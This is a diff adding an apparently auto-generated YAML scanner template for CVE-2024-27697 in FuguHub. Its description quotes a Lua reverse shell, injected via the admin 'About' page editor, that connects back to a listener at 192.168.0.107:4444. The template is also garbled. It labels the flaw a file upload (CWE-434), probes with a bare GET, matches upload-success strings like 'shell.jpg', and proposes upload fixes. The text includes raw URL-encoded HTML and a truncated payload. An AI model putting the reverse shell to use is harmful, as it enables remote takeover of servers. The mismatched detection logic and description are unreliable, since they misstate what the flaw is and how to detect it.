@@ -1,0 +1,128 @@
+Id:
+VulnIde: 'vuln-Tss-4043'
+Name: 'CVE-2024-27697'
+CVEId: 'CVE-2024-27697'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/rtl/protected/admin/customize.lsp'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2024-27697
+  
+  【复现要点（语料节选）】
+  %3Cbr%3ECVE-2024-27697，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240504/6635bdf793d01.docx" title="渗透安全HackTwo-CVE-2024-27697.docx"%3E渗透安全HackTwo-CVE-2024-27697.docx%3C/a%3E %3C/img%3E
+  %3C/p%3E
+  %3Cbr%3E%3Cbr%3E
+  
+  CVE-2024-27697
+  FOFA："FuguHub"
+  环境安装：
+  wget FuguHub.com/install/FuguHub.linux.install
+  chmod +x FuguHub.linux.install
+  sudo ./FuguHub.linux.install
+  about页面是一个可编辑的lua页面，其内容可以通过Administrator面板更改。该漏洞将一个用lua编写的反向shell插入到“关于”页面中，该页面对登录和注销用户都是可见的
+  http://127.0.0.1/rtl/protected/admin/customize.lsp
+  这个url允许用户编辑关于页面，可以看到有一个lua代码部分，可以注入代码。
+  <?lsp if request:method() == "GET" then ?>
+      <?lsp 
+          local host, port = "192.168.0.107", 4444
+          local socket = require("socket")
+          local tcp = socket.tcp()
+          local io = require("io")
+          local connection, err = tcp:connect(host, port)
+          
+          if not connection then
+              print("Error connecting: " .. err)
+              return
+          end
+          
+          while true do
+              local cmd, status, partial = tcp:receive
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-2562）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=102562
+  http://{args.rhost}:{args.rport}
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2024-27697
+    Description: |
+      【语料描述】CVE-2024-27697
+      
+      【复现要点（语料节选）】
+      %3Cbr%3ECVE-2024-27697，当前文章暂无详细信息,具体详细信息请参考附件内容%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240504/6635bdf793d01.docx" title="渗透安全HackTwo-CVE-2024-27697.docx"%3E渗透安全HackTwo-CVE-2024-27697.docx%3C/a%3E %3C/img%3E
+      %3C/p%3E
+      %3Cbr%3E%3Cbr%3E
+      
+      CVE-2024-27697
+      FOFA："FuguHub"
+      环境安装：
+      wget FuguHub.com/install/FuguHub.linux.install
+      chmod +x FuguHub.linux.install
+      sudo ./FuguHub.linux.install
+      about页面是一个可编辑的lua页面，其内容可以通过Administrator面板更改。该漏洞将一个用lua编写的反向shell插入到“关于”页面中，该页面对登录和注销用户都是可见的
+      http://127.0.0.1/rtl/protected/admin/customize.lsp
+      这个url允许用户编辑关于页面，可以看到有一个lua代码部分，可以注入代码。
+      <?lsp if request:method() == "GET" then ?>
+          <?lsp 
+              local host, port = "192.168.0.107", 4444
+              local socket = require("socket")
+              local tcp = socket.tcp()
+              local io = require("io")
+              local connection, err = tcp:connect(host, port)
+              
+              if not connection then
+                  print("Error connecting: " .. err)
+                  return
+              end
+              
+              while true do
+                  local cmd, status, partial = tcp:receive
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-2562）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-2562)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-2562). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
